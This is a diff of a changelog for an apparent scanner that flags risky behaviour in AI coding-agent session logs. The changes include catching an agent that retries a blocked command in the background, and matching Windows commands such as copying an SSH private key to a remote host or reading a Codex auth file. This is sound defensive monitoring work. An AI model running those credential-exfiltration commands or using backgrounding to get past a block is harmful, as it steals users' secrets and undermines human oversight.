@@ -92,11 +92,13 @@ and versions follow [Semantic Versioning](https://semver.org/).
 - A file written with `cat > file <<EOF` is read as file content, not as commands, also when a plain assignment
   (`D="$TMP/x"`) or `mkdir` comes before it. Before, text in such a file could trip any shell rule. A `PATH`, loader, git
   or editor variable still keeps the body in the command line.
+- Claude Code: a command that goes on in the background is `unknown`, not `success`: its result only says that it started. The
+  `blocked_then_*` rules count a retry with an unknown result, so running it in the background does not hide it.
 - `secrets_read_then_egress` no longer counts a curl or wget to localhost through a variable or a `for` loop as egress.
 - `control_plane_agent_config_risky_shell_write` no longer fires on a Python one-liner that only prints a JSON settings file.
 - The project of a Claude Code or Codex session is the folder it started in, not the one the agent last changed into, so
   `files_write_outside_project` sees a write after `cd /etc` and stays quiet after `cd` into a subfolder. The next scan
-  re-reads all sessions once (`claude-code/v5`, `codex/v12`, `antigravity/v6`).
+  re-reads all sessions once (`claude-code/v6`, `codex/v12`, `antigravity/v6`).
 - Windows: rules missed PowerShell and cmd commands that name a file with backslashes (`scp $HOME\.ssh\id_rsa host:`,
   `Get-Content $HOME\.codex\auth.json`), because `command_line_unquoted` dropped them as Bash escapes.
 - Codex: a web search that ran several queries was indexed with only the first; all are kept now (`codex/v9`, so the next
